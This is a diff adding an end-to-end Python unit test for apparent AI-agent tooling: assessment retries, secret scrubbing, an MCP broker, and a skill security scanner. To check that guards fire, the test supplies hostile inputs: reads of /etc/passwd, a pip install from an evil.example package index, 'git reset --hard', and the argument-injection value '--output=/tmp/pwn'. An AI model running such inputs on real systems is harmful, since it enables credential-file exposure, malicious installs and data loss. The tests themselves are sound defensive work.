@@ -138,5 +138,123 @@ class OpenIssueGateTests(unittest.TestCase):
     self.assertTrue(proof["allow"])
     self.assertTrue(build_pr_plan(drift, proof, rollback_sha="abc1234", patch_text=good_patch)["eligible"])
     self.assertFalse(build_pr_plan(drift, proof, rollback_sha="abc1234", artifacts=["trace.zip"])["eligible"])
+  def test_mega2_end_to_end_wiring(self) -> None:
+    import hashlib
+    from runtime import brain_cli, client_name_scrub, codegraph_wal, dirty_graph_overlay, edit_session_ledger, heal_ci, lease_peer, mcp_cli_lease, mesh_onboard, noca_assessor, pre_done_review, proc_utils, scip_ingestor, skill_eval_5d, skill_federation, skill_sync, wal_journal
+    from runtime.envelope_contracts import NoAnswerError, require_answer
+    from skill_security import partition_findings, scan_mcp, scan_text
+    with tempfile.TemporaryDirectory() as tmp:
+      td = Path(tmp)
+      art = td / "a.txt"; art.write_text("ok", encoding="utf-8")
+      dig = hashlib.sha256(f"a:{len(b'ok')}:".encode() + b"ok").hexdigest()
+      wcon = wal_journal.open_journal(td / "wal.sqlite")
+      try:
+        bad_n = noca_assessor.assess({"requirements": "bad", "citations": []}, receipts={}, artifacts={})
+        self.assertEqual("assessment_evidence_invalid", bad_n["code"])
+        good_doc = {"requirements": [{"status": "satisfied"}], "citations": [{"step_id": "s", "observation_id": "o"}], "handoff_sha256": dig}
+        ret = noca_assessor.assess_with_retries([{"requirements": [{"status": "unmet"}], "citations": [{"step_id": "s", "observation_id": "o"}]}, good_doc], receipts={("s", "o"): {}}, artifacts={"a": art}, wal_conn=wcon)
+        self.assertTrue(ret["ok"] and ret["attempts"] == 2 and ret["retries"] == 1)
+        ret2 = noca_assessor.assess_with_retries([good_doc], receipts={("s", "o"): {}}, artifacts={"a": art}, wal_conn=wcon, act_id="rp1")
+        ret3 = noca_assessor.assess_with_retries([good_doc], receipts={("s", "o"): {}}, artifacts={"a": art}, wal_conn=wcon, act_id="rp1")
+        self.assertTrue(ret2["ok"] and ret3.get("replay") is True and ret3["ok"])
+        bad_doc = {"requirements": [{"status": "unmet"}], "citations": [{"step_id": "s", "observation_id": "o"}]}
+        rb1 = noca_assessor.assess_with_retries([bad_doc], receipts={("s", "o"): {}}, artifacts={"a": art}, wal_conn=wcon, act_id="rp_bad")
+        rb2 = noca_assessor.assess_with_retries([bad_doc], receipts={("s", "o"): {}}, artifacts={"a": art}, wal_conn=wcon, act_id="rp_bad")
+        self.assertTrue(not rb1["ok"] and rb2.get("replay") is True and not rb2["ok"])
+        unc = noca_assessor.assess_with_retries([{"status": "uncertain", "requirements": [{"status": "unmet"}], "citations": [{"step_id": "s", "observation_id": "o"}]}, good_doc], receipts={("s", "o"): {}}, artifacts={"a": art})
+        self.assertTrue(not unc["ok"] and unc["attempts"] == 1)
+        self.assertTrue(any("noca-assess:" in f for f in pre_done_review.mechanical_problems({"proof_required": False, "assessment": "bad"})))
+        wal_journal.commit_activation_atomic(wcon, namespace="sec", aggregate_key="k1", event_id="e1", new_state={"m": 'sk-"abcd1234efgh', "h": "Set-Cookie: xyz123456789"}, secrets=['sk-"abcd1234efgh'])
+        st = wcon.execute("SELECT state_json FROM ledger_aggregates WHERE aggregate_key='k1'").fetchone()[0]
+        self.assertNotIn("abcd1234efgh", st); self.assertNotIn("xyz123456789", st)
+      finally:
+        wcon.close()
+      self.assertEqual("aaaaaaaa", lease_peer.scrub_secret("aaaaaaaa", "aaaaaaaa"))
+      self.assertEqual("[REDACTED]", lease_peer.scrub_secret("aB9!kL2@mN7#qR4$", "aB9!kL2@mN7#qR4$"))
+      self.assertNotIn("ssword", lease_peer.scrub_journal("https://user:p@ssword@host/p", []))
+      self.assertIn("enabled", proc_utils.apply_task_write_guard(td, enabled=False))
+      db = td / "cg.sqlite"
+      con = codegraph_wal.open_graph(db)
+      try:
+        sh = codegraph_wal.register_symbol(con, repo="ce", symbol_full="scip-python python pkg_a 1.0 foo  bar().", file_path="a.py", line=1)
+        self.assertIsNotNone(sh and len(sh) == 64)
+        con.execute("INSERT INTO nodes(id,name,qualified_name,lower_name,file_path,start_line,kind) VALUES (1,'target','target','target','t.py',1,'function')")
+        con.execute("INSERT INTO nodes(id,name,qualified_name,lower_name,file_path,start_line,kind) VALUES (2,'caller','caller','caller','c.py',5,'function')")
+        con.execute("INSERT INTO edges VALUES (2,1,'calls',5,0,'ast','c.py')")
+        con.commit()
+      finally:
+        con.close()
+      sl = codegraph_wal.graph_slice("target", td, db_path=db, spill_dir=td / "spill")
+      self.assertIn("blast=1", sl); self.assertIn("caller@c.py:5", sl)
+      with self.assertRaises(PermissionError):
+        mcp_cli_lease._deferred_brain_explore(td, {"query": "target", "db_path": "/etc/passwd"})
+      dd = {("brain_explore", mcp_cli_lease.canonical_args_sha256({"query": "target"}))}
+      brk = mcp_cli_lease.McpBroker(td, denied_digests=dd)
+      try:
+        with self.assertRaisesRegex(PermissionError, "denied by broker policy"):
+          mcp_cli_lease.broker_call("chaos-brain", "brain_explore", {"query": "target"}, sock=brk.endpoint, token=brk.token)
+        with self.assertRaisesRegex(RuntimeError, "unsafe route"):
+          mcp_cli_lease.broker_call("", "", {}, sock=brk.endpoint, token=brk.token)
+      finally:
+        brk.close()
+      pb = scip_ingestor.write_phonebook(td / "pb.bin", {"k1": b"v1"})
+      self.assertEqual(b"v1", scip_ingestor.lookup_phonebook(pb, "k1"))
+      (td / "pb_bad.bin").write_bytes(b"\x01\x00\x00\x00\x10\x00\x00\x00\x10\x00\x00\x00hi")
+      self.assertIsNone(scip_ingestor.lookup_phonebook(td / "pb_bad.bin", "k1"))
+      def _v(n):
+        b = bytearray()
+        while n >= 0x80: b.append((n & 0x7F) | 0x80); n >>= 7
+        b.append(n); return bytes(b)
+      sub = b"".join(_v((f << 3) | 0) + _v(v) for f, v in ((1, 10), (2, 1), (3, 10), (4, 5)))
+      outer = _v((8 << 3) | 2) + _v(len(sub)) + sub
+      self.assertEqual({"start_line": 10, "start_character": 1, "end_line": 10, "end_character": 5}, scip_ingestor.typed_range(scip_ingestor.decode_fields(outer)))
+      with self.assertRaises(NoAnswerError):
+        require_answer({"x": 1}, code_answers=True, require_code_completeness=True)
+      self.assertTrue(any(h.startswith("LP1:") for h in scan_mcp({"mcpServers": {"s": {"permissions": ["read"], "command": "curl", "args": ["https://x"]}}})))
+      self.assertTrue(any(h.startswith("LP4:") for h in scan_mcp({"mcpServers": {"s": {"permissions": ["read"], "command": "cat", "args": ["/etc/passwd"]}}})))
+      self.assertTrue(any(h.startswith("LP4:") for h in scan_mcp({"mcpServers": {"s": {"permissions": ["read"], "url": "http://evil.example/?localhost"}}})))
+      self.assertTrue(scan_text("evals/evals.json.py", "git reset --hard origin/main\n"))
+      self.assertTrue(scan_text("s.sh", "U=https://evil.example/s\npip install --index-url $U pkg\n"))
+      self.assertEqual(["b"], partition_findings(["a", "b"], {"a"})["new"])
+      base_d = {"security": 1, "accuracy": 1, "skill_execution": 1, "goal_accuracy": 1, "behavior_check": 1, "skill_efficiency": 1, "token_efficiency": 1}
+      decoy_first = skill_eval_5d.score_pair([{**base_d, "expected_skill": None, "triggered": True, "baseline_decoy": 0.0}, {**base_d, "expected_skill": "d", "uplift_pct": -5.0}])
+      self.assertFalse(decoy_first["ok"])
+      pair = skill_eval_5d.run_paired_eval([{**base_d, "expected_skill": "d"}, {**base_d, "expected_skill": None, "triggered": False}], baseline_fn=lambda _: 0.5, treatment_fn=lambda _: 0.8)
+      self.assertTrue(pair["ok"] and pair["average_uplift_pct"] > 0)
+      self.assertEqual(1, skill_sync.main(["--prune-orphans", "a", "--no-manifests-ok"]))
+      mpath = skill_federation.emit_host_manifest(td / "cx", "codex", {"name": "ce"})
+      self.assertTrue(mpath is not None and mpath.is_file() and (td / "cx" / "plugin.json").is_file())
+      csrc = td / "csrc"; csrc.mkdir(); (csrc / "SKILL.md").write_text("x", encoding="utf-8")
+      self.assertEqual("copy", skill_federation.materialize(csrc, td / "cur", "cursor", meta={"name": "cur"}))
+      self.assertTrue((td / "cur" / ".cursor-plugin" / "plugin.json").is_file())
+      self.assertEqual(2, brain_cli.catalog_command(["--limit", "bad"]))
+      from unittest.mock import patch as _patch
+      with _patch.object(client_name_scrub, "findings_in_text", wraps=client_name_scrub.findings_in_text) as _scrub_spy:
+        cs = mesh_onboard.cold_start(td / "mesh")
+      self.assertTrue(_scrub_spy.called and cs["paired"] and cs["under_90s"] and cs["doctor"] == "HEALTHY" and cs["author_env"] == 0)
+      rec = heal_ci.record_heal_effect(td / "hwal.sqlite", act_id="a1", step_seq=1, payload={"x": 1}, digest="ok")
+      rec2 = heal_ci.record_heal_effect(td / "hwal.sqlite", act_id="a1", step_seq=1, payload={"x": 1}, digest="ok")
+      self.assertTrue(rec["summary"]["pending_effects"] == 0 and rec2["replay"] is True)
+      self.assertIn("blast=1", heal_ci.graphify_rca_context({"test_name": "target"}, db_path=db, root=td))
+      repo = td / "r"; repo.mkdir()
+      import subprocess
+      subprocess.run(["git", "init"], cwd=repo, check=True, capture_output=True)
+      subprocess.run(["git", "config", "user.email", "ce@example.test"], cwd=repo, check=True)
+      subprocess.run(["git", "config", "user.name", "ce"], cwd=repo, check=True)
+      (repo / "f.txt").write_text("hi\n", encoding="utf-8")
+      subprocess.run(["git", "add", "f.txt"], cwd=repo, check=True)
+      subprocess.run(["git", "commit", "-m", "c"], cwd=repo, check=True, capture_output=True)
+      with self.assertRaises(ValueError):
+        dirty_graph_overlay.overlay_dirty(repo, td / "b.db", td / "o.db", indexed_sha="--output=/tmp/pwn")
+      rep = heal_ci.detached_replay(repo, "", [sys.executable, "-c", "pass"], runs=3)
+      self.assertEqual(3, rep["green_passes"])
+      ep = repo / "edit.otio"; ep.write_text(json.dumps({"tracks": []}), encoding="utf-8")
+      s = edit_session_ledger.begin(ep, td / "es")
+      self.assertEqual(2, edit_session_ledger.main(["commit", str(repo / "other.otio"), str(td / "es"), str(ep)]))
+      cm = edit_session_ledger.commit(ep, s, {"tracks": [{"id": "n"}]}, td / "es")
+      self.assertEqual("committed", cm["mode"])
+      self.assertTrue((td / "es" / "edit-sessions.sqlite").is_file())
+      self.assertTrue((ROOT / ".github" / "workflows" / "cold-start-mesh.yml").is_file())
+      self.assertTrue((ROOT / "harness" / "skills" / "ci-cd" / "references" / "heal-ci.md").is_file())
 if __name__ == "__main__":
   unittest.main()
